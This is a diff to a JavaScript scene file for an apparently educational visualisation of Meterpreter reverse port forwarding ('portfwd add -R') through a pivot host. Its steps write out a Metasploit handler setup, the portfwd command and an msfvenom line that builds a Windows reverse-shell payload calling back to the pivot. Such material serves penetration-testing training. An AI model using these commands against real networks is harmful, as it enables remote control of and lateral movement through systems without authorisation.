@@ -1,6 +1,6 @@
 (window.PIVOT_SCENES ||= []).push(
 {id:'msf-reverse',app:'Meterp',g:'Meterpreter',tab:'portfwd -R',tl:'Meterpreter :5555',title:'Meterpreter portfwd add -R -l 4446 -p 9002 -L 203.0.113.10',
-key:'Meterpreter’s version of ssh -R: the pivot listens, and connections that reach it are relayed up the session to your handler.',
+key:'Meterpreter’s ssh -R: the pivot listens, and connections that reach it are relayed up the session to your handler.',
 cmp:['portfwd add -R','jump01, Meterpreter :9002','jump01 → you :5555','msfconsole → 203.0.113.10:4446','Handler sees 203.0.113.10'],
 chips:{
  a1:{h:'A',s:0,t:'msfconsole · handler',sk:'0.0.0.0:4446',l:1},
@@ -11,19 +11,19 @@ chips:{
 steps:[
 {h:'Same problem as ssh -R',blk:1,ca:['a1','a3','p1','w1'],hl:['a1'],la:[['c','tun','198.51.100.20:40312','203.0.113.10:5555','Meterpreter session',['p1','a3']]],
  x:'The handler waits on 4446 on your host. Windows can’t route to you, so its payload needs a callback address on the pivot.',
- cmd:'use exploit/multi/handler\nset payload windows/x64/meterpreter/reverse_tcp\nset LPORT 4446\nset LHOST 0.0.0.0\nrun',
+ cmd:'msf > use exploit/multi/handler\nmsf > set payload windows/x64/meterpreter/reverse_tcp\nmsf > set LPORT 4446\nmsf > set LHOST 0.0.0.0\nmsf > run',
  f:[{p:['w1','Wt','xW'],t:'SYN → 203.0.113.10:4446',k:'new',x:1,xt:'no route'}]},
 {h:'portfwd -R makes the pivot listen',ca:['p2'],hl:['p2'],
- x:'Read the flags this way: <code>-l</code> and <code>-L</code> always describe your side (connect to 203.0.113.10:4446). In -R mode, <code>-p 9002</code> is the port the pivot listens on. The listener lives inside the Meterpreter process, so <code>GatewayPorts</code> doesn’t apply, but the pivot’s host firewall still does.',
+ x:'<code>-l</code> and <code>-L</code> describe your side: 203.0.113.10:4446. <code>-p 9002</code> is where the pivot listens. The listener lives in Meterpreter, so <code>GatewayPorts</code> doesn’t apply, but the pivot’s firewall does.',
  cmd:'meterpreter > portfwd add -R -l 4446 -p 9002 -L 203.0.113.10\nmeterpreter > background',
  f:[{p:['a3','p1'],t:'TLV: listen on :9002',k:'tun'},{p:['p1','p2'],t:'bind 0.0.0.0:9002',k:'loc'}]},
 {h:'Windows dials the pivot',hl:['p2'],la:[['f','new','10.40.10.30:49711','10.40.10.5:9002','payload → Meterpreter listener',['w1','p2']]],
- x:'The payload was built with the pivot’s internal address and the -p port. The Meterpreter process on the pivot accepts the connection.',
- cmd:'msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.40.10.5 LPORT=9002 -f exe -o winagent.exe',
+ x:'The payload was built with the pivot’s internal address and the -p port. Meterpreter on the pivot accepts the connection.',
+ cmd:'kali$ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.40.10.5 LPORT=9002 -f exe -o winagent.exe',
  f:[{p:['w1','p2'],t:'SYN → 10.40.10.5:9002',k:'new'}]},
 {h:'Bytes ride up the existing session',hl:['a3'],
- x:'Meterpreter reads the incoming bytes and sends them as TLVs up the carrier, toward msfconsole. This time the data moves in the same direction as the carrier.',
+ x:'Meterpreter reads the incoming bytes and sends them as TLVs up the carrier to msfconsole. This time data moves the same way as the carrier.',
  f:[{p:['p2','p1','a3'],t:'TLV: relayed bytes',k:'tun'}]},
 {h:'msfconsole dials your handler',hl:['a1'],la:[['l','loc','203.0.113.10:42210','203.0.113.10:4446','msfconsole relay → handler',['a3','a1']]],
- x:'msfconsole connects to the <code>-L</code>:<code>-l</code> address, 203.0.113.10:4446, and session 2 opens. Its peer shows your own IP, not Windows’, because the relay is the client here.',
+ x:'msfconsole connects to 203.0.113.10:4446 (<code>-L</code>:<code>-l</code>) and session 2 opens. The handler sees your own IP, not Windows’, because the relay is the client.',
  f:[{p:['a3','a1'],t:'SYN → 203.0.113.10:4446',k:'loc'},{p:['w1','p2','p1','a3','a1'],t:'stage request',k:'data'},{p:['a1','a3','p1','p2','w1'],t:'Meterpreter stage',k:'data'}]}]});
